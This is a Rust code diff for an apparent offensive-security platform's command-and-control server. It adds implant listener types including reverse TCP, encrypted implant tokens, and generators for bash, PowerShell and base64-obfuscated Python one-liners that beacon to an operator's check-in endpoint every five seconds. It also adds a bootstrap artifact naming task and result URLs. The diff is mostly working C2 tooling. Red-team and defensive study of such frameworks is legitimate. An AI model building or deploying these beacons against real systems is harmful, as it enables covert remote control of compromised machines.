@@ -10,6 +10,7 @@ use axum::middleware::Next;
 use axum::response::{IntoResponse, Response};
 use axum::routing::{get, post};
 use axum::Router;
+use base64::Engine;
 use serde_json::{json, Value};
 use sha2::{Digest, Sha256};
 use sqlx::Row;
@@ -39,6 +40,41 @@ fn required(payload: &Value, key: &str) -> Result<String, ApiError> {
 
 fn new_id(prefix: &str) -> String {
     format!("{prefix}_{}", Uuid::new_v4().simple())
+}
+
+fn supported_listener_type(value: &str) -> bool {
+    matches!(
+        value,
+        "http" | "http_beacon" | "https_beacon" | "tcp_reverse" | "websocket"
+    )
+}
+
+fn shell_quote(value: &str) -> String {
+    format!("'{}'", value.replace('\'', "'\"'\"'"))
+}
+
+fn powershell_quote(value: &str) -> String {
+    format!("'{}'", value.replace('\'', "''"))
+}
+
+async fn listener_implant_token(
+    state: &AppState,
+    row: &sqlx::sqlite::SqliteRow,
+) -> Result<String, ApiError> {
+    let encrypted = row
+        .try_get::<String, _>("encryption_key")
+        .unwrap_or_default();
+    if encrypted.starts_with("v1:") {
+        return crate::secrets::decrypt_for_state(state, &encrypted);
+    }
+    let stored = row.get::<String, _>("implant_token");
+    if stored.len() == 64 && stored.bytes().all(|byte| byte.is_ascii_hexdigit()) {
+        return Err(ApiError::Conflict(
+            "listener credential is not recoverable; recreate the listener before building payloads"
+                .into(),
+        ));
+    }
+    Ok(stored)
 }
 
 struct RunningListener {
@@ -353,6 +389,12 @@ async fn create_listener(
 ) -> Result<Json<Value>, ApiError> {
     let name = required(&payload, "name")?;
     let listener_type = required(&payload, "type")?;
+    if !supported_listener_type(&listener_type) {
+        return Err(ApiError::BadRequest(
+            "listener type must be http, http_beacon, https_beacon, tcp_reverse or websocket"
+                .into(),
+        ));
+    }
     ensure_project_access(
         &state,
         &authenticated,
@@ -375,8 +417,9 @@ async fn create_listener(
     let now = sqlite_time_now();
     let capture_token = Uuid::new_v4().simple().to_string();
     let token_hash = hex::encode(Sha256::digest(capture_token.as_bytes()));
+    let token_ciphertext = crate::secrets::encrypt_for_state(&state, &capture_token)?;
     sqlx::query(
-        "INSERT INTO c2_listeners (id, project_id, name, type, bind_host, bind_port, profile_id, encryption_key, implant_token, status, config_json, remark, owner_user_id, created_at) VALUES (?, ?, ?, ?, ?, ?, ?, '', ?, 'stopped', ?, ?, ?, ?)",
+        "INSERT INTO c2_listeners (id, project_id, name, type, bind_host, bind_port, profile_id, encryption_key, implant_token, status, config_json, remark, owner_user_id, created_at) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, 'stopped', ?, ?, ?, ?)",
     )
     .bind(&id)
     .bind(payload.get("project_id").and_then(Value::as_str).filter(|value| !value.is_empty()))
@@ -385,6 +428,7 @@ async fn create_listener(
     .bind(bind_host)
     .bind(bind_port)
     .bind(payload.get("profile_id").and_then(Value::as_str).filter(|value| !value.is_empty()))
+    .bind(token_ciphertext)
     .bind(&token_hash)
     .bind(payload.get("config").cloned().unwrap_or_else(|| json!({})).to_string())
     .bind(payload.get("remark").and_then(Value::as_str).unwrap_or_default())
@@ -405,7 +449,7 @@ async fn listener_row(
     id: &str,
 ) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
     sqlx::query(
-        "SELECT id, project_id, name, type, bind_host, bind_port, profile_id, implant_token, config_json, remark, owner_user_id, status, created_at, started_at, last_error FROM c2_listeners WHERE id = ?",
+        "SELECT id, project_id, name, type, bind_host, bind_port, profile_id, encryption_key, implant_token, config_json, remark, owner_user_id, status, created_at, started_at, last_error FROM c2_listeners WHERE id = ?",
     )
     .bind(id)
     .fetch_optional(state.db.pool())
@@ -1414,6 +1458,7 @@ async fn payload_oneliner(
 ) -> Result<Json<Value>, ApiError> {
     let listener_id = required(&payload, "listener_id")?;
     let row = authorize_listener_row(&state, &authenticated, &listener_id).await?;
+    let token = listener_implant_token(&state, &row).await?;
     let kind = required(&payload, "kind")?;
     let host = payload
         .get("host")
@@ -1435,11 +1480,26 @@ async fn payload_oneliner(
         "/check_in",
     ))?;
     let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
+    let token_assignment = format!("token={}", shell_quote(&token));
+    let endpoint_assignment = format!("endpoint={}", shell_quote(&endpoint));
+    let curl = "curl -fsS -H \"Authorization: Bearer $token\" -H 'Content-Type: application/json' -d '{\"user_agent\":\"csai-oneliner\"}' \"$endpoint\"";
     let oneliner = match kind.as_str() {
-        "bash" => format!("while true; do curl -fsS -X POST {endpoint}; sleep 5; done"),
-        "python" | "python3" => format!("python3 -c \"import time,urllib.request; exec('while True:\\n urllib.request.urlopen(urllib.request.Request(\\\"{endpoint}\\\", data=b\\\"{{}}\\\", method=\\\"POST\\\")); time.sleep(5)')\""),
-        "powershell" => format!("while ($true) {{ Invoke-WebRequest -Uri '{endpoint}' -Method Post; Start-Sleep 5 }}"),
-        "curl_beacon" => format!("curl -fsS -X POST {endpoint}"),
+        "bash" => format!("{token_assignment}; {endpoint_assignment}; while true; do {curl}; sleep 5; done"),
+        "python" | "python3" => {
+            let script = format!(
+                "import json,time,urllib.request\ntoken={}\nendpoint={}\nwhile True:\n request=urllib.request.Request(endpoint, data=json.dumps({{\"user_agent\":\"csai-oneliner\"}}).encode(), headers={{\"Authorization\":\"Bearer \"+token,\"Content-Type\":\"application/json\"}}, method=\"POST\")\n urllib.request.urlopen(request, timeout=15).read()\n time.sleep(5)\n",
+                serde_json::to_string(&token).unwrap_or_else(|_| "\"\"".into()),
+                serde_json::to_string(&endpoint).unwrap_or_else(|_| "\"\"".into())
+            );
+            let encoded = base64::engine::general_purpose::STANDARD.encode(script);
+            format!("python3 -c \"import base64;exec(base64.b64decode('{encoded}'))\"")
+        }
+        "powershell" => format!(
+            "$token={}; $endpoint={}; while ($true) {{ Invoke-WebRequest -Uri $endpoint -Method Post -Headers @{{Authorization=\"Bearer $token\"}} -ContentType 'application/json' -Body '{{\"user_agent\":\"csai-oneliner\"}}'; Start-Sleep 5 }}",
+            powershell_quote(&token),
+            powershell_quote(&endpoint)
+        ),
+        "curl_beacon" => format!("{token_assignment}; {endpoint_assignment}; {curl}"),
         _ => return Err(ApiError::BadRequest("unsupported oneliner kind".into())),
     };
     Ok(Json(json!({
@@ -1447,6 +1507,7 @@ async fn payload_oneliner(
         "kind": kind,
         "host": host,
         "port": port,
+        "authenticated": true,
     })))
 }
 
@@ -1462,6 +1523,7 @@ async fn payload_build(
 ) -> Result<Json<Value>, ApiError> {
     let listener_id = required(&payload, "listener_id")?;
     let row = authorize_listener_row(&state, &authenticated, &listener_id).await?;
+    let token = listener_implant_token(&state, &row).await?;
     let target_os = text(&payload, "os");
     let arch = text(&payload, "arch");
     let target_os = if target_os.is_empty() { "linux".into() } else { target_os };
@@ -1481,6 +1543,11 @@ async fn payload_build(
         .map(str::to_owned)
         .unwrap_or_else(|| row.get::<String, _>("bind_host"));
     let port = row.get::<i64, _>("bind_port");
+    let scheme = if row.get::<String, _>("type").contains("https") {
+        "https"
+    } else {
+        "http"
+    };
     let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
         .unwrap_or_else(|_| json!({}));
     let checkin_path = validate_route_path(&configured_path(
@@ -1488,16 +1555,35 @@ async fn payload_build(
         "beacon_check_in_path",
         "/check_in",
     ))?;
+    let tasks_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_tasks_path",
+        "/tasks",
+    ))?;
+    let result_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_result_path",
+        "/result",
+    ))?;
+    let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
     let artifact = format!(
-        "CyberStrikeAI C2 bootstrap artifact\nlistener={listener_id}\ntarget={target_os}/{arch}\nendpoint=http://{host}:{port}{checkin_path}\n"
+        "CyberStrikeAI C2 HTTP beacon bootstrap\nlistener={listener_id}\ntarget={target_os}/{arch}\nauthorization=Bearer {token}\ncheck_in={endpoint}\ntasks={scheme}://{host}:{port}{tasks_path}?session_id=<SESSION_ID>\nresult={scheme}://{host}:{port}{result_path}\ncontent_type=application/json\n"
     );
     let directory = payload_dir(&state);
     tokio::fs::create_dir_all(&directory)
         .await
         .map_err(|error| ApiError::Internal(error.to_string()))?;
-    tokio::fs::write(directory.join(&filename), artifact.as_bytes())
+    let path = directory.join(&filename);
+    tokio::fs::write(&path, artifact.as_bytes())
         .await
         .map_err(|error| ApiError::Internal(error.to_string()))?;
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        tokio::fs::set_permissions(&path, std::fs::Permissions::from_mode(0o600))
+            .await
+            .map_err(|error| ApiError::Internal(error.to_string()))?;
+    }
     sqlx::query(
         "INSERT INTO c2_payload_artifacts (filename, payload_id, listener_id, owner_user_id, created_at) VALUES (?, ?, ?, ?, ?)",
     )
